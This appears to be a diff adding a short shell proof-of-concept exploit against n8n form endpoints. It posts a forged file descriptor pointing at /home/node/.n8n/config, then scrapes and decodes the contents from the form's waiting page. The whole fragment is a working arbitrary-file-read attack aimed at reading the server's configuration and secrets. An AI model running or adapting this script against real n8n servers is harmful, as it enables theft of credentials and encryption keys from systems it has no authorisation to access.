@@ -1,0 +1,17 @@
+WAITING_URL=$(curl -s -X POST "$TARGET" \
+-H "Content-Type: application/json" \
+-d '{
+"files": {
+"resume": {
+"filepath": "/home/node/.n8n/config",
+"originalFilename": "config.json",
+"mimetype": "application/json",
+"size": 38
+}
+}
+}' | jq -r '.formWaitingUrl')
+sleep 2
+curl -s "$WAITING_URL" \
+| grep -oP '(?<=const binary = ")[^"]+' \
+| python3 -c "import sys,json; from urllib.parse import unquote; \
+data=json.loads(unquote(sys.stdin.read().strip())); print(data['data'])"
